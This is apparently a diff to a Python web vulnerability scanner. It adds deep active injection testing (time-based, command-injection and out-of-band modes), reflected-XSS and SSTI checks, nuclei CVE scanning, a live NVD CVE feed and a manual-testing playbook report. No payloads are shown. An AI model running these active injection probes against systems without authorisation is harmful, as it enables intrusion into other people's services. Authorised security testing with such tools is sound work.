@@ -3892,6 +4952,19 @@ def main():
     result.routes    = sorted(list(all_routes))
     result.endpoints = sorted(list(all_endpoints))
 
+    # 19b. DEEP active injection across the WHOLE discovered parameter surface
+    if getattr(args, "deep", False):
+        console.print("\n[bold]19b. Deep Active Injection[/bold]" if HAS_RICH else "\n19b. Deep Injection")
+        dtargets = active_param_targets(result, scan_urls, base_url)
+        console.print(f"  Testing {len(dtargets)} parameterised URL(s) "
+                      f"[{'ACTIVE: time/cmdi/OOB on' if args.active else 'safe: error/boolean/diff only'}]")
+        for df in run_deep_injection(dtargets, oob=args.oob, active=args.active):
+            all_findings.append(df)
+        # reflected-XSS + SSTI across every discovered parameterised URL, not just base
+        for u in dtargets[:20]:
+            for xf in detect_reflected_xss(u): all_findings.append(xf)
+            for sf in detect_ssti(u):          all_findings.append(sf)
+
     # 20. S3
     if args.s3:
         console.print("\n[bold]20. Cloud Storage Check[/bold]" if HAS_RICH else "\n20. Cloud Storage")
@@ -3916,7 +4989,8 @@ def main():
     if args.nuclei:
         console.print("\n[bold]22. nuclei Scan[/bold]" if HAS_RICH else "\n22. nuclei")
         for url in scan_urls[:3]:
-            for n in run_nuclei(url, out_dir):
+            for n in run_nuclei(url, out_dir, include_cve=args.cve,
+                                update_templates=getattr(args, "update_templates", False)):
                 if "error" in n: all_passed.append(f"nuclei: {n['error']}")
                 else: all_findings.append(n)
 
@@ -3925,6 +4999,13 @@ def main():
         console.print("\n[bold]23. CVE Fingerprints[/bold]" if HAS_RICH else "\n23. CVE")
         for url in scan_urls[:5]:
             for cf in check_cve_fingerprints(url): all_findings.append(cf)
+
+    # 23b. Live NVD CVE feed — fresh CVEs matched to detected technologies
+    if getattr(args, "cve_feed", False):
+        console.print("\n[bold]23b. Live CVE Feed (NVD)[/bold]" if HAS_RICH else "\n23b. CVE Feed")
+        feed = run_cve_feed(result)
+        console.print(f"  {len(feed)} fresh CVE lead(s) from NVD for detected tech")
+        for cf in feed: all_findings.append(cf)
 
     # 24. Import Dalfox
     if args.import_dalfox:
@@ -4012,6 +5093,10 @@ def main():
 
     generate_markdown(result, md_path)
     console.print(f"\n📄 Markdown: {md_path}")
+    if args.manual:
+        mp = out_dir / f"{stem}_MANUAL.md"
+        generate_manual_playbook(result, domain, base_url, scan_urls, tool_rows, mp)
+        console.print(f"📄 Manual  : {mp}")
     if args.json:
         generate_json(result, jp)
         console.print(f"📄 JSON    : {jp}")
